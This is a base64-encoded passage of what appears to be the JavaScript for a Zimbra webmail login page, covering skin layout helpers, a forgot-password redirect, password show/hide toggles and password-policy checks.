osZnVsbFNjcmVlbjp7CmNvbnRhaW5lcnM6WyIhc2tpbl90ZF90cmVlIiwiIXNraW5fdGRfdHJlZV9hcHBfc2FzaCJdfQosYWxsQWRzOnsKY29udGFpbmVyczpbInNraW5fdHJfdG9wX2FkIiwic2tpbl90ZF9zaWRlYmFyX2FkIiwic2tpbl90cl9ib3R0b21fYWQiLCJza2luX3RyX3RyZWVfdG9wX2FkIiwic2tpbl90cl90cmVlX2JvdHRvbV9hZCJdfQosaGlkZVNlYXJjaEluQ29tcG9zZTp0cnVlLG5vdGlmaWNhdGlvbkJhbm5lcjoiL3NraW5zL19iYXNlL2xvZ29zL05vdGlmaWNhdGlvbkJhbm5lcl9ncmV5LmdpZj92PTIyMTEwODA1MzUxOCJ9Owp3aW5kb3cuQmFzZVNraW49Wm1Ta2luOwpabVNraW4ucHJvdG90eXBlPXsKc2hvdzpmdW5jdGlvbih0LGUsbCl7CnZhciBhPXRoaXMuaGludHNbdF0mJnRoaXMuaGludHNbdF0uY29udGFpbmVyczsKaWYoYSl7CmlmKHR5cGVvZiBhPT0iZnVuY3Rpb24iKXsKYS5hcHBseSh0aGlzLFtlIT1mYWxzZV0pOwpza2luLl9yZWZsb3dBcHAoKTsKcmV0dXJuCn0KaWYodHlwZW9mIGE9PSJzdHJpbmciKXsKYT1bYV0KfQp2YXIgcz1mYWxzZTsKZm9yKHZhciByPTA7CnI8YS5sZW5ndGg7CnIrKyl7CnZhciBoPWFbcl07CnZhciBvPWgucmVwbGFjZSgvXiEvLCIiKTsKdmFyIG49aCE9bzsKaWYodGhpcy5fc2hvd0VsKG8sbj8hZTplKSl7CnM9dHJ1ZQp9fQppZihzJiYhbCl7CnNraW4uX3JlZmxvd0FwcCgpCn19fQosaGlkZTpmdW5jdGlvbihlLHQpewp0aGlzLnNob3coZSxmYWxzZSx0KQp9Cixnb3RvQXBwOmZ1bmN0aW9uKGUsdCl7CmFwcEN0eHQuZ2V0QXBwQ29udHJvbGxlcigpLmFjdGl2YXRlQXBwKGUsbnVsbCx0KQp9Cixnb3RvUHJlZnM6ZnVuY3Rpb24oZSl7CmlmKGFwcEN0eHQuZ2V0Q3VycmVudEFwcE5hbWUoKSE9Wm1BcHAuUFJFRkVSRU5DRVMpewp2YXIgdD1uZXcgQWp4Q2FsbGJhY2sodGhpcyx0aGlzLl9nb3RvUHJlZlBhZ2UsW2VdKTsKdGhpcy5nb3RvQXBwKFptQXBwLlBSRUZFUkVOQ0VTLHQpCn1lbHNlewp0aGlzLl9nb3RvUHJlZlBhZ2UoZSkKfX0KLG1lcmdlT2JqZWN0czpmdW5jdGlvbihlLG8pewppZihlPT1udWxsKXsKZT17fQp9CmZvcih2YXIgYT0xOwphPGFyZ3VtZW50cy5sZW5ndGg7CmErKyl7CnZhciBuPWFyZ3VtZW50c1thXTsKZm9yKHZhciB0IGluIG4pewp2YXIgcz1lW3RdOwppZih0eXBlb2Ygcz09Im9iamVjdCImJiEocyBpbnN0YW5jZW9mIEFycmF5KSl7CnRoaXMubWVyZ2VPYmplY3RzKGVbdF0sblt0XSk7CmNvbnRpbnVlCn0KaWYoIWVbdF0pewplW3RdPW5bdF0KfX19CnJldHVybiBlCn0KLGdldFRyZWVXaWR0aDpmdW5jdGlvbigpewpyZXR1cm4gRHd0LmdldFNpemUodGhpcy5fZ2V0RWwodGhpcy5oaW50cy50cmVlLmNvbnRhaW5lcnNbMF0pKS54Cn0KLHNldFRyZWVXaWR0aDpmdW5jdGlvbihlKXsKdGhpcy5fc2V0Q29udGFpbmVyU2l6ZXMoInRyZWUiLGUsbnVsbCkKfQosc2hvd1RvcEFkOmZ1bmN0aW9uKGUpewppZihza2luLl9zaG93RWwoInNraW5fdHJfdG9wX2FkIixlKSl7CnNraW4uX3JlZmxvd0FwcCgpCn19CixoaWRlVG9wQWQ6ZnVuY3Rpb24oKXsKc2tpbi5zaG93VG9wQWQoZmFsc2UpCn0KLGdldFRvcEFkQ29udGFpbmVyOmZ1bmN0aW9uKCl7CnJldHVybiBza2luLl9nZXRFbCgic2tpbl9jb250YWluZXJfdG9wX2FkIikKfQosc2hvd1NpZGViYXJBZDpmdW5jdGlvbihlKXsKdmFyIHQ9InNraW5fdGRfc2lkZWJhcl9hZCI7CmlmKGUhPW51bGwpewpEd3Quc2V0U2l6ZSh0LGUpCn0KaWYoc2tpbi5fc2hvd0VsKHQpKXsKc2tpbi5fcmVmbG93QXBwKCkKfX0KLGhpZGVTaWRlYmFyQWQ6ZnVuY3Rpb24oKXsKdmFyIGU9InNraW5fdGRfc2lkZWJhcl9hZCI7CmlmKHNraW4uX2hpZGVFbChlKSl7CnNraW4uX3JlZmxvd0FwcCgpCn19CixnZXRTaWRlYmFyQWRDb250YWluZXI6ZnVuY3Rpb24oKXsKcmV0dXJuIHRoaXMuX2dldEVsKCJza2luX2NvbnRhaW5lcl9zaWRlYmFyX2FkIikKfQosaGFuZGxlTm90aWZpY2F0aW9uOmZ1bmN0aW9uKHQsZSl7fQosX2dldEVsOmZ1bmN0aW9uKGUpewpyZXR1cm4odHlwZW9mIGU9PSJzdHJpbmciP2RvY3VtZW50LmdldEVsZW1lbnRCeUlkKGUpOmUpCn0KLF9zaG93RWw6ZnVuY3Rpb24obyxpKXsKdmFyIHQ9dGhpcy5fZ2V0RWwobyk7CmlmKCF0KXsKcmV0dXJuCn0KdmFyIGE7CmlmKGk9PWZhbHNlKXsKYT0ibm9uZSIKfWVsc2V7CnZhciBlPXQudGFnTmFtZTsKaWYoZT09IlREIil7CmE9InRhYmxlLWNlbGwiCn1lbHNlewppZihlPT0iVFIiKXsKYT0idGFibGUtcm93Igp9ZWxzZXsKYT0iYmxvY2siCn19fQppZihhIT10LnN0eWxlLmRpc3BsYXkpewp0LnN0eWxlLmRpc3BsYXk9YTsKcmV0dXJuIHRydWUKfWVsc2V7CnJldHVybiBmYWxzZQp9fQosX2hpZGVFbDpmdW5jdGlvbihlKXsKcmV0dXJuIHRoaXMuX3Nob3dFbChlLGZhbHNlKQp9CixfcmVwYXJlbnRFbDpmdW5jdGlvbihpLGUpewp2YXIgYT10aGlzLl9nZXRFbChlKTsKdmFyIHQ9YSYmdGhpcy5fZ2V0RWwoaSk7CmlmKHQpewphLmFwcGVuZENoaWxkKHQpCn19Cixfc2V0Q29udGFpbmVyU2l6ZXM6ZnVuY3Rpb24obixhLGUpewp2YXIgbz10aGlzLmhpbnRzW25dLnJlc2l6ZUNvbnRhaW5lcnN8fHRoaXMuaGludHNbbl0uY29udGFpbmVyczsKZm9yKHZhciB0PTA7CnQ8by5sZW5ndGg7CnQrKyl7CkR3dC5zZXRTaXplKG9bdF0sYSxudWxsKQp9fQosX3JlZmxvd0FwcDpmdW5jdGlvbigpewppZih3aW5kb3cuX3ppbWJyYU1haWwpewp3aW5kb3cuX3ppbWJyYU1haWwuZ2V0QXBwVmlld01ncigpLmZpdEFsbCgpCn19CixfZ290b1ByZWZQYWdlOmZ1bmN0aW9uKGEpewppZihhPT1udWxsKXsKcmV0dXJuCn0KdmFyIGk9YXBwQ3R4dC5nZXRBcHAoWm1BcHAuUFJFRkVSRU5DRVMpOwp2YXIgdD1pLmdldFByZWZDb250cm9sbGVyKCk7CnZhciBlPXQuZ2V0UHJlZnNWaWV3KCk7CmUuc2VsZWN0U2VjdGlvbihhKQp9fTsKd2luZG93LnNraW49bmV3IFptU2tpbigpOwp2YXIgbGluayA9IGdldEVsZW1lbnQoImJhbm5lckxpbmsiKTsKaWYgKGxpbmspIHsKICAgIGxpbmsuaHJlZiA9IHNraW4uaGludHMuYmFubmVyLnVybDsKfQoKCgovLyBzaG93IGEgbWVzc2FnZSBpZiB0aGV5IHNob3VsZCBiZSB1c2luZyB0aGUgJ3N0YW5kYXJkJyBjbGllbnQsIGJ1dCBoYXZlIGNob3NlbiAnYWR2YW5jZWQnIGluc3RlYWQKZnVuY3Rpb24gY2xpZW50Q2hhbmdlKHNlbGVjdFZhbHVlKSB7CiAgICB2YXIgZGl2ID0gZ2V0RWxlbWVudCgiWkxvZ2luVW5zdXBwb3J0ZWQiKTsKICAgIGlmIChkaXYpCiAgICBkaXYuc3R5bGUuZGlzcGxheSA9ICdub25lJzsKfQoKZnVuY3Rpb24gZm9yZ290UGFzc3dvcmQoKSB7Cgl2YXIgYWNjb3VudElucHV0ID0gZ2V0RWxlbWVudCgidXNlcm5hbWUiKS52YWx1ZTsKCXZhciBxdWVyeVBhcmFtcyA9IGVuY29kZVVSSSgiYWNjb3VudD0iICsgYWNjb3VudElucHV0KTsKCXZhciB1cmwgPSAiL3B1YmxpYy9QYXNzd29yZFJlY292ZXJ5LmpzcD8iICsgbG9jYXRpb24uc2VhcmNoOwoKCWlmIChhY2NvdW50SW5wdXQgIT09ICcnKSB7CgkJdXJsICs9IChsb2NhdGlvbi5zZWFyY2ggIT09ICcnID8gJyYnIDogJycpICsgZW5jb2RlVVJJKCJhY2NvdW50PSIgKyBhY2NvdW50SW5wdXQpOwoJfQoKCXdpbmRvdy5sb2NhdGlvbi5ocmVmID0gdXJsOwp9CgpmdW5jdGlvbiBkaXNhYmxlRW5hYmxlKHR4dCkgewogICAgdmFyIGJ0ID0gZ2V0RWxlbWVudCgndmVyaWZ5QnV0dG9uJyk7CiAgICBpZiAodHh0LnZhbHVlICE9ICcnKSB7CiAgICAgICAgYnQuZGlzYWJsZWQgPSBmYWxzZTsKICAgIH0KICAgIGVsc2UgewogICAgICAgIGJ0LmRpc2FibGVkID0gdHJ1ZTsKICAgIH0KfSAKZnVuY3Rpb24gaGlkZVRvb2x0aXAoKSB7CiAgICBnZXRFbGVtZW50KCdaTG9naW5XaGF0c1RoaXMnKS5zdHlsZS5kaXNwbGF5PSdub25lJzsKfQpmdW5jdGlvbiBzaG93VG9vbHRpcCgpewogICAgZ2V0RWxlbWVudCgnWkxvZ2luV2hhdHNUaGlzJykuc3R5bGUuZGlzcGxheT0iYmxvY2siCn0KCmZ1bmN0aW9uIGdldEVsZW1lbnQoaWQpIHsKICAgIHJldHVybiBkb2N1bWVudC5nZXRFbGVtZW50QnlJZChpZCk7Cn0KCmZ1bmN0aW9uIHNob3dQYXNzd29yZCgpIHsKICAgIHNob3dIaWRlUGFzc3dvcmRGaWVsZHMoZ2V0RWxlbWVudCgicGFzc3dvcmQiKSwgZ2V0RWxlbWVudCgic2hvd1NwYW4iKSwgZ2V0RWxlbWVudCgiaGlkZVNwYW4iKSkKfQpmdW5jdGlvbiBzaG93TmV3UGFzc3dvcmQoKSB7CiAgICBzaG93SGlkZVBhc3N3b3JkRmllbGRzKGdldEVsZW1lbnQoIm5ld1Bhc3N3b3JkIiksIGdldEVsZW1lbnQoIm5ld1Bhc3N3b3JkU2hvd1NwYW4iKSwgZ2V0RWxlbWVudCgibmV3UGFzc3dvcmRIaWRlU3BhbiIpKTsKfQpmdW5jdGlvbiBzaG93Q29uZmlybVBhc3N3b3JkKCkgewogICAgc2hvd0hpZGVQYXNzd29yZEZpZWxkcyhnZXRFbGVtZW50KCJjb25maXJtIiksIGdldEVsZW1lbnQoImNvbmZpcm1TaG93U3BhbiIpLCBnZXRFbGVtZW50KCJjb25maXJtSGlkZVNwYW4iKSk7Cn0KCmZ1bmN0aW9uIHNob3dIaWRlUGFzc3dvcmRGaWVsZHMocGFzc0VsZW0sIHNob3dTcGFuRWxlbSwgaGlkZVNwYW5FbGVtKSB7CiAgICBpZiAocGFzc0VsZW0udHlwZSA9PT0gInBhc3N3b3JkIikgewogICAgICAgIHBhc3NFbGVtLnR5cGUgPSAidGV4dCI7CiAgICAgICAgc2hvd1NwYW5FbGVtLnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7CiAgICAgICAgaGlkZVNwYW5FbGVtLnN0eWxlLmRpc3BsYXkgPSAiYmxvY2siOwogICAgfSBlbHNlIHsKICAgICAgICBwYXNzRWxlbS50eXBlID0gInBhc3N3b3JkIjsKICAgICAgICBzaG93U3BhbkVsZW0uc3R5bGUuZGlzcGxheSA9ICJibG9jayI7CiAgICAgICAgaGlkZVNwYW5FbGVtLnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7CiAgICB9Cn0KCmZ1bmN0aW9uIG9uTG9hZCgpIHsKCXZhciBsb2dpbkZvcm0gPSBkb2N1bWVudC5sb2dpbkZvcm07CglpZiAobG9naW5Gb3JtLnVzZXJuYW1lKSB7CgkJaWYgKGxvZ2luRm9ybS51c2VybmFtZS52YWx1ZSAhPSAiIikgewoJCQlsb2dpbkZvcm0ucGFzc3dvcmQuZm9jdXMoKTsgLy9pZiB1c2VybmFtZSBzZXQsIGZvY3VzIG9uIHBhc3N3b3JkCgkJfQoJCWVsc2UgewoJCQlsb2dpbkZvcm0udXNlcm5hbWUuZm9jdXMoKTsKCQl9Cgl9CgljbGllbnRDaGFuZ2UoInByZWZlcnJlZCIpOwoJaWYgKGZhbHNlICYmIGxvZ2luRm9ybS50b3RwY29kZSkgewogICAgICAgIGxvZ2luRm9ybS50b3RwY29kZS5mb2N1cygpOwogICAgICAgIH0KICAgIH0KCnZhciBvbGRQYXNzd29yZElucHV0ID0gZ2V0RWxlbWVudCgicGFzc3dvcmQiKTsKdmFyIG5ld1Bhc3N3b3JkSW5wdXQgPSBnZXRFbGVtZW50KCJuZXdQYXNzd29yZCIpOwp2YXIgY29uZmlybVBhc3N3b3JkSW5wdXQgPSBnZXRFbGVtZW50KCJjb25maXJtIik7CnZhciBsb2dpbkJ1dHRvbiA9IGdldEVsZW1lbnQoImxvZ2luQnV0dG9uIik7CnZhciBlcnJvck1lc3NhZ2VEaXYgPSBnZXRFbGVtZW50KCJlcnJvck1lc3NhZ2VEaXYiKTsKdmFyIGFsbFJ1bGVzTWF0Y2hlZCA9IGZhbHNlOwoKaWYobmV3UGFzc3dvcmRJbnB1dCkgewogICAgbG9naW5CdXR0b24uZGlzYWJsZWQgPSB0cnVlOwp9CgppZigiIiA9PT0gIiIpewogICAgZXJyb3JNZXNzYWdlRGl2LnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7Cn0KCnZhciBlbmFibGVkUnVsZXMgPSBbXTsKdmFyIHN1cHBvcnRlZFJ1bGVzID0gWwogICAgewogICAgICAgIHR5cGUgOiAiemltYnJhUGFzc3dvcmRNaW5MZW5ndGgiLAogICAgICAgIGNoZWNrSW1nIDogZ2V0RWxlbWVudCgibWluTGVuZ3RoQ2hlY2tJbWciKSwKICAgICAgICBjbG9zZUltZyA6IGdldEVsZW1lbnQoIm1pbkxlbmd0aENsb3NlSW1nIikKICAgIH0sCiAgICB7CiAgICAgICAgdHlwZSA6ICJ6aW1icmFQYXNzd29yZE1pblVwcGVyQ2FzZUNoYXJzIiwKICAgICAgICBjaGVja0ltZyA6IGdldEVsZW1lbnQoIm1pblVwcGVyQ2FzZUNoZWNrSW1nIiksCiAgICAgICAgY2xvc2VJbWcgOiBnZXRFbGVtZW50KCJtaW5VcHBlckNhc2VDbG9zZUltZyIpCiAgICB9LAogICAgewogICAgICAgIHR5cGUgOiAiemltYnJhUGFzc3dvcmRNaW5Mb3dlckNhc2VDaGFycyIsCiAgICAgICAgY2hlY2tJbWcgOiBnZXRFbGVtZW50KCJtaW5Mb3dlckNhc2VDaGVja0ltZyIpLAogICAgICAgIGNsb3NlSW1nIDogZ2V0RWxlbWVudCgibWluTG93ZXJDYXNlQ2xvc2VJbWciKQogICAgfSwKICAgIHsKICAgICAgICB0eXBlIDogInppbWJyYVBhc3N3b3JkTWluTnVtZXJpY0NoYXJzIiwKICAgICAgICBjaGVja0ltZyA6IGdldEVsZW1lbnQoIm1pbk51bWVyaWNDaGFyc0NoZWNrSW1nIiksCiAgICAgICAgY2xvc2VJbWcgOiBnZXRFbGVtZW50KCJtaW5OdW1lcmljQ2hhcnNDbG9zZUltZyIpCiAgICB9LAogICAgewogICAgICAgIHR5cGUgOiAiemltYnJhUGFzc3dvcmRNaW5QdW5jdHVhdGlvbkNoYXJzIiwKICAgICAgICBjaGVja0ltZyA6IGdldEVsZW1lbnQoIm1pblB1bmN0dWF0aW9uQ2hhcnNDaGVja0ltZyIpLAogICAgICAgIGNsb3NlSW1nIDogZ2V0RWxlbWVudCgibWluUHVuY3R1YXRpb25DaGFyc0Nsb3NlSW1nIikKICAgIH0sCiAgICB7CiAgICAgICAgdHlwZSA6ICJ6aW1icmFQYXNzd29yZE1pbkRpZ2l0c09yUHVuY3MiLAogICAgICAgIGNoZWNrSW1nIDogZ2V0RWxlbWVudCgibWluRGlnaXRzT3JQdW5jc0NoZWNrSW1nIiksCiAgICAgICAgY2xvc2VJbWcgOiBnZXRFbGVtZW50KCJtaW5EaWdpdHNPclB1bmNzQ2xvc2VJbWciKQogICAgfSwKICAgIHsKICAgICAgICB0eXBlIDogInppbWJyYVBhc3N3b3JkQWxsb3dVc2VybmFtZSIsCiAgICAgICAgY2hlY2tJbWcgOiBnZXRFbGVtZW50KCJhbGxvd1VzZXJuYW1lQ2hlY2tJbWciKSwKICAgICAgICBjbG9zZUltZyA6IGdldEVsZW1lbnQoImFsbG93VXNlcm5hbWVDbG9zZUltZyIpCiAgICB9Cl07CgppZiAoMCl7CiAgICBlbmFibGVkUnVsZXMucHVzaChzdXBwb3J0ZWRSdWxlcy5maW5kKGZ1bmN0aW9uKHJ1bGUpeyByZXR1cm4gcnVsZS50eXBlID09PSAiemltYnJhUGFzc3dvcmRNaW5MZW5ndGgifSkpOwp9CgppZiAoMCkgewogICAgZW5hYmxlZFJ1bGVzLnB1c2goc3VwcG9ydGVkUnVsZXMuZmluZChmdW5jdGlvbihydWxlKXsgcmV0dXJuIHJ1bGUudHlwZSA9PT0gInppbWJyYVBhc3N3b3JkTWluVXBwZXJDYXNlQ2hhcnMifSkpOwp9CgppZiAoMCkgewogICAgZW5hYmxlZFJ1bGVzLnB1c2goc3VwcG9ydGVkUnVsZXMuZmluZChmdW5jdGlvbihydWxlKXsgcmV0dXJuIHJ1bGUudHlwZSA9PT0gInppbWJyYVBhc3N3b3JkTWluTG93ZXJDYXNlQ2hhcnMifSkpOwp9CgppZiAoMCkgewogICAgZW5hYmxlZFJ1bGVzLnB1c2goc3VwcG9ydGVkUnVsZXMuZmluZChmdW5jdGlvbihydWxlKXsgcmV0dXJuIHJ1bGUudHlwZSA9PT0gInppbWJyYVBhc3N3b3JkTWluTnVtZXJpY0NoYXJzIn0pKTsKfQoKaWYgKDApIHsKICAgIGVuYWJsZWRSdWxlcy5wdXNoKHN1cHBvcnRlZFJ1bGVzLmZpbmQoZnVuY3Rpb24ocnVsZSl7IHJldHVybiBydWxlLnR5cGUgPT09ICJ6aW1icmFQYXNzd29yZE1pblB1bmN0dWF0aW9uQ2hhcnMifSkpOwp9CgppZiAoMCkgewogICAgZW5hYmxlZFJ1bGVzLnB1c2goc3VwcG9ydGVkUnVsZXMuZmluZChmdW5jdGlvbihydWxlKXsgcmV0dXJuIHJ1bGUudHlwZSA9PT0gInppbWJyYVBhc3N3b3JkTWluRGlnaXRzT3JQdW5jcyJ9KSk7Cn0KCmlmICh0cnVlKSB7CiAgICBlbmFibGVkUnVsZXMucHVzaChzdXBwb3J0ZWRSdWxlcy5maW5kKGZ1bmN0aW9uKHJ1bGUpeyByZXR1cm4gcnVsZS50eXBlID09PSAiemltYnJhUGFzc3dvcmRBbGxvd1VzZXJuYW1lIn0pKTsKfQoKZnVuY3Rpb24gY29tcGFyZUNvbmZpcm1QYXNzKCkgewogICAgaWYgKGdldEVsZW1lbnQoIm5ld1Bhc3N3b3JkIikudmFsdWUgPT09IGdldEVsZW1lbnQoImNvbmZpcm0iKS52YWx1ZSkgewogICAgICAgIGVycm9yTWVzc2FnZURpdi5zdHlsZS5kaXNwbGF5ID0gIm5vbmUiOwogICAgICAgIHJldHVybiB0cnVlOwogICAgfSBlbHNlIHsKICAgICAgICBldmVudC5wcmV2ZW50RGVmYXVsdCgpOwogICAgICAgIGVycm9yTWVzc2FnZURpdi5zdHlsZS5kaXNwbGF5ID0gImJsb2NrIjsKICAgICAgICBlcnJvck1lc3NhZ2VEaXYuaW5uZXJIVE1MID0gIiI7CiAgICAgICAgcmV0dXJuIGZhbHNlOwogICAgfQp9CgpmdW5jdGlvbiBjaGVjayhjaGVja0ltZywgY2xvc2VJbWcpIHsKICAgIGNsb3NlSW1nLnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7CiAgICBjaGVja0ltZy5zdHlsZS5kaXNwbGF5ID0gImlubGluZSI7Cn0KZnVuY3Rpb24gdW5DaGVjayhjaGVja0ltZywgY2xvc2VJbWcpIHsKICAgIGNsb3NlSW1nLnN0eWxlLmRpc3BsYXkgPSAiaW5saW5lIjsKICAgIGNoZWNrSW1nLnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7Cn0KZnVuY3Rpb24gcmVzZXRJbWcoY29uZGl0aW9uLCBjaGVja0ltZywgY2xvc2VJbWcpewogICAgY29uZGl0aW9uID8gY2hlY2soY2hlY2tJbWcsIGNsb3NlSW1nKSA6IHVuQ2hlY2soY2hlY2tJbWcsIGNsb3NlSW1nKTsKfQpmdW5jdGlvbiBjb21wYXJlTWF0Y2hlZFJ1bGVzKG1hdGNoZWRSdWxlKSB7CiAgICBlbmFibGVkUnVsZXMuZm9yRWFjaChmdW5jdGlvbihydWxlKSB7CiAgICAgICAgaWYgKG1hdGNoZWRSdWxlLmZpbmRJbmRleChmdW5jdGlvbihtUnVsZSkgeyByZXR1cm4gbVJ1bGUudHlwZSA9PT0gcnVsZS50eXBlfSkgPj0gMCkgewogICAgICAgICAgICBjaGVjayhydWxlLmNoZWNrSW1nLCBydWxlLmNsb3NlSW1nKTsKICAgICAgICB9IGVsc2UgewogICAgICAgICAgICB1bkNoZWNrKHJ1bGUuY2hlY2tJbWcsIHJ1bGUuY2xvc2VJbWcpOwogICAgICAgIH0KICAgIH0pCn0KCmZ1bmN0aW9uIHNldGxvZ2luQnV0dG9uRGlzYWJsZWQoY29uZGl0aW9uKSB7CiAgICBpZiAoY29uZGl0aW9uKSB7CiAgICAgICAgbG9naW5CdXR0b24uZGlzYWJsZWQgPSB0cnVlOwogICAgfSBlbHNlIHsKICAgICAgICBpZiAob2xkUGFzc3dvcmRJbnB1dC52YWx1ZSAhPT0gIiIpIHsKICAgICAgICAgICAgbG9naW5CdXR0b24uZGlzYWJsZWQgPSBmYWxzZTsKICAgICAgICB9CiAgICB9Cn0KCi8vIEZ1bmN0aW9uIHRvIGNoZWNrIHNwZWNpYWwgY2hhcmFjdGVyCmZ1bmN0aW9uIGlzQXNjaWlQdW5jKGNoKSB7CiAgICByZXR1cm4gKGNoID49IDMzICYmIGNoIDw9IDQ3KSB8fCAvLyAhICIgIyAkICUgJiAnICggKSAqICsgLCAtIC4gLwogICAgKGNoID49IDU4ICYmIGNoIDw9IDY0KSB8fCAvLyA6IDsgPCA9ID4gPyBACiAgICAoY2ggPj0gOTEgJiYgY2ggPD0gOTYpIHx8IC8vIFsgXCBdIF4gXyBgCiAgICAoY2ggPj0gMTIzICYmIGNoIDw9IDEyNik7IC8vIHsgfCB9IH4KfQoKZnVuY3Rpb24gcGFyc2VDaGFyc0Zyb21QYXNzd29yZChwYXNzd29yZFN0cmluZykgewogICAgY29uc3QgdXBwZXJzID0gW10sCiAgICAgICAgbG93ZXJzID0gW10sCiAgICAgICAgbnVtYmVycyA9IFtdLAogICAgICAgIHB1bmN0dWF0aW9ucyA9IFtdLAogICAgICAgIGludmFsaWRDaGFycyA9IFtdLAogICAgICAgIGludmFsaWRQdW5jcyA9IFtdOwoKICAgIGNvbnN0IGNoYXJzID0gcGFzc3dvcmRTdHJpbmcuc3BsaXQoJycpOwoKICAgIGNoYXJzLmZvckVhY2goZnVuY3Rpb24gKGNoYXIpIHsKICAgICAgICBjb25zdCBjaGFyQ29kZSA9IGNoYXIuY2hhckNvZGVBdCgwKTsKICAgICAgICBsZXQgaXNJbnZhbGlkID0gZmFsc2U7CgogICAgICAgIGlmICgiIikgewogICAgICAgICAgICB0cnkgewogICAgICAgICAgICAgICAgaWYgKCFjaGFyLm1hdGNoKG5ldyBSZWdFeHAoIiIsICdnJykpKSB7CiAgICAgICAgICAgICAgICAgICAgaW52YWxpZENoYXJzLnB1c2goY2hhcik7CiAgICAgICAgICAgICAgICAgICAgaXNJbnZhbGlkID0gdHJ1ZTsKICAgICAgICAgICAgICAgIH0KICAgICAgICAgICAgfSBjYXRjaCAoZXJyb3IpIHsKICAgICAgICAgICAgICAgIGNvbnNvbGUuZXJyb3IoZXJyb3IpOwogICAgICAgICAgICB9CiAgICAgICAgfQoKICAgICAgICBpZiAoIWlzSW52YWxpZCkgewogICAgICAgICAgICBpZiAoY2hhckNvZGUgPj0gNjUgJiYgY2hhckNvZGUgPD0gOTApIHsKICAgICAgICAgICAgICAgIHVwcGVycy5wdXNoKGNoYXIpOwogICAgICAgICAgICB9IGVsc2UgaWYgKGNoYXJDb2RlID49IDk3ICYmIGNoYXJDb2RlIDw9IDEyMikgewogICAgICAgICAgICAgICAgbG93ZXJzLnB1c2goY2hhcik7CiAgICAgICAgICAgIH0gZWxzZSBpZiAoY2hhckNvZGUgPj0gNDggJiYgY2hhckNvZGUgPD0gNTcpIHsKICAgICAgICAgICAgICAgIG51bWJlcnMucHVzaChjaGFyKTsKICAgICAgICAgICAgfSBlbHNlIGlmICgiIikgewogICAgICAgICAgICAgICAgdHJ5IHsKICAgICAgICAgICAgICAgICAgICBjaGFyLm1hdGNoKG5ldyBSZWdFeHAoIiIsICdnJykpCiAgICAgICAgICAgICAgICAgICAgICAgID8gcHVuY3R1YXRpb25zLnB1c2goY2hhcikKICAgICAgICAgICAgICAgICAgICAgICAgOiBpbnZhbGlkUHVuY3MucHVzaChjaGFyKTsKICAgICAgICAgICAgICAgIH0gY2F0Y2ggKGVycm9yKSB7CiAgICAgICAgICAgICAgICAgICAgY29uc29sZS5lcnJvcihlcnJvcik7CiAgICAgICAgICAgICAgICB9CiAgICAgICAgICAgIH0gZWxzZSBpZiAoaXNBc2NpaVB1bmMoY2hhckNvZGUpKSB7CiAgICAgICAgICAgICAgICBwdW5jdHVhdGlvbnMucHVzaChjaGFyKTsKICAgICAgICAgICAgfQogICAgICAgIH0KICAgIH0pOwoKICAgIHJldHVybiB7CiAgICAgICAgdXBwZXJzOiB1cHBlcnMsCiAgICAgICAgbG93ZXJzOiBsb3dlcnMsCiAgICAgICAgbnVtYmVyczogbnVtYmVycywKICAgICAgICBwdW5jdHVhdGlvbnM6IHB1bmN0dWF0aW9ucywKICAgICAgICBpbnZhbGlkQ2hhcnM6IGludmFsaWRDaGFycywKICAgICAgICBpbnZhbGlkUHVuY3M6IGludmFsaWRQdW5jcwogICAgfTsKfTsKCmZ1bmN0aW9uIGhhbmRsZU5ld1Bhc3N3b3JkQ2hhbmdlKCkgewogICAgdmFyIGN1cnJlbnRWYWx1ZSA9IG5ld1Bhc3N3b3JkSW5wdXQudmFsdWU7CiAgICB2YXIgcGFyc2VkQ2hhcnMgPSBwYXJzZUNoYXJzRnJvbVBhc3N3b3JkKGN1cnJlbnRWYWx1ZSk7CiAgICB2YXIgbWF0Y2hlZFJ1bGUgPSBbXTsKCiAgICBpZiAoMCl7CiAgICAgICAgaWYgKGN1cnJlbnRWYWx1ZS5sZW5ndGggPj0gMCkgewogICAgICAgICAgICBtYXRjaGVkUnVsZS5wdXNoKHt0eXBlIDogInppbWJyYVBhc3N3b3JkTWluTGVuZ3RoIn0pOwogICAgICAgIH0KICAgIH0KCiAgICBpZiAoMCkgewogICAgICAgIGlmIChwYXJzZWRDaGFycy51cHBlcnMubGVuZ3RoID49IDApIHsKICAgICAgICAgICAgbWF0Y2hlZFJ1bGUucHVzaCh7dHlwZSA6ICJ6aW1icmFQYXNzd29yZE1pblVwcGVyQ2FzZUNoYXJzIn0pOwogICAgICAgIH0KICAgIH0KCiAgICBpZiAoMCkgewogICAgICAgIGlmIChwYXJzZWRDaGFycy5sb3dlcnMubGVuZ3RoID49IDApIHsKICAgICAgICAgICAgbWF0Y2hlZFJ1bGUucHVzaCh7dHlwZSA6ICJ6aW1icmFQYXNzd29yZE1pbkxvd2VyQ2FzZUNoYXJzIn0pOwogICAgICAgIH0KICAgIH0KCiAgICBpZiAoMCkgewogICAgICAgIGlmIChwYXJzZWRDaGFycy5udW1iZXJzLmxlbmd0aCA+PSAwKSB7CiAgICAgICAgICAgIG1hdGNoZWRSdWxlLnB1c2goe3R5cGUgOiAiemltYnJhUGFzc3dvcmRNaW5OdW1lcmljQ2hhcnMifSk7CiAgICAgICAgfQogICAgfQoKICAgIGlmICgwKSB7CiAgICAgICAgaWYgKHBhcnNlZENoYXJzLnB1bmN0dWF0aW9ucy5sZW5ndGggPj0gMCkgewogICAgICAgICAgICBtYXRjaGVkUnVsZS5wdXNoKHt0eXBlIDogInppbWJyYVBhc3N3b3JkTWluUHVuY3R1YXRpb25DaGFycyJ9KTsKICAgICAgICB9CiAgICB9CgogICAgaWYgKDApIHsKICAgICAgICBpZiAocGFyc2VkQ2hhcnMucHVuY3R1YXRpb25zLmxlbmd0aCArIHBhcnNlZENoYXJzLm51bWJlcnMubGVuZ3RoID49IDApIHsKICAgICAgICAgICAgbWF0Y2hlZFJ1bGUucHVzaCh7dHlwZSA6ICJ6aW1icmFQYXNzd29yZE1pbkRpZ2l0c09yUHVuY3MifSk7CiAgICAgICAgfQogICAgfQogICAgCiAgICBpZiAodHJ1ZSkgewogICAgICAgIGlmICghY3VycmVudFZhbHVlLmluY2x1ZGVzKCIiKSkgewogICAgICAgICAgICBtYXRjaGVkUnVsZS5wdXNoKHt0eXBlIDogInppbWJyYVBhc3N3b3JkQWxsb3dVc2VybmFtZSJ9KTsKICAgICAgICB9CiAgICB9CgogICAgaWYobWF0Y2h